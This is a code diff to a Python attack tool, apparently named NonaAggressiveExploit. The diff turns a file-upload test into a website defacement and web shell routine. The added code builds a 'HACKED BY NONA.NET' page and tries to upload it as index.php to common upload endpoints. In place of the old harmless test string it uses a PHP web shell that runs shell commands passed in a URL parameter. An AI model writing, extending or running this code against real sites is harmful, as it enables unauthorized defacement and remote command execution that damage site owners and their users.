@@ -816,8 +816,21 @@ class NonaAggressiveExploit:
                 pass
     
     def aggressive_file_upload(self):
-        """Attempt file upload exploitation"""
-        print(f"\n🔥 [UPLOAD] Attempting File Upload")
+        """Attempt file upload exploitation and defacement"""
+        print(f"\n🔥 [UPLOAD/DEFACE] Attempting File Upload and Defacement")
+        
+        # Deface payload (index.html, index.php, etc.)
+        deface_html = """
+        <html>
+        <head><title>HACKED BY NONA.NET</title></head>
+        <body style="background-color:black; color:red; text-align:center; font-family:monospace;">
+            <h1>HACKED BY NONA.NET</h1>
+            <p>Your security is nonexistent.</p>
+            <p>We are everywhere.</p>
+            <img src="https://media.giphy.com/media/V4NSR1NG2p0_4V9GR5/giphy.gif" width="400">
+        </body>
+        </html>
+        """
         
         # Common upload endpoints
         upload_endpoints = [
@@ -845,9 +858,9 @@ class NonaAggressiveExploit:
                 if resp.status_code < 400:
                     print(f"  📍 Upload endpoint: {upload_url}")
                     
-                    # Try to upload a test file
-                    if self.test_upload(upload_url):
-                        return True
+                    # Try to upload deface page
+                    if self.test_upload(upload_url, deface_html):
+                        print(f"    🚩 DEFACEMENT ATTEMPTED: {upload_url}")
                         
             except:
                 pass
@@ -858,18 +871,25 @@ class NonaAggressiveExploit:
         
         return False
     
-    def test_upload(self, upload_url):
-        """Test file upload functionality"""
+    def test_upload(self, upload_url, deface_content=None):
+        """Test file upload functionality and attempt defacement"""
         print(f"    📤 Testing upload...")
         
-        # Create a test file
-        test_content = "<?php echo 'TEST_UPLOAD_SUCCESSFUL_' . uniqid(); ?>"
+        # Use deface content if provided, otherwise generic shell
+        if deface_content:
+            test_content = deface_content
+            filename = 'index.php'
+            mime_type = 'text/html'
+        else:
+            test_content = "<?php if(isset($_GET['cmd'])){ system($_GET['cmd']); } ?>"
+            filename = 'shell.php'
+            mime_type = 'application/x-php'
         
         files = {
-            'file': ('test.php', test_content, 'application/x-php'),
-            'upload': ('test.php', test_content, 'application/x-php'),
-            'image': ('test.php', test_content, 'application/x-php'),
-            'fileToUpload': ('test.php', test_content, 'application/x-php'),
+            'file': (filename, test_content, mime_type),
+            'upload': (filename, test_content, mime_type),
+            'image': (filename, test_content, mime_type),
+            'fileToUpload': (filename, test_content, mime_type),
         }
         
         # Try different parameter names
@@ -880,20 +900,15 @@ class NonaAggressiveExploit:
                 
                 resp = self.session.post(upload_url, data=data, files=files_dict, timeout=15)
                 
-                if resp.status_code == 200:
+                if resp.status_code == 200 or resp.status_code == 302:
                     print(f"    ⚡ Upload attempted with param: {param_name}")
                     
-                    # Check response for success indicators
-                    response_text = resp.text.lower()
-                    if 'success' in response_text or 'upload' in response_text or 'file' in response_text:
-                        print(f"    ✅ Upload may have succeeded!")
-                        
-                        # Try to find the uploaded file
-                        if self.find_uploaded_file('test.php'):
-                            return True
+                    # Try to find the uploaded file
+                    if self.find_uploaded_file(filename):
+                        return True
                             
             except Exception as e:
-                print(f"    ❌ Upload error: {e}")
+                continue
         
         return False
     
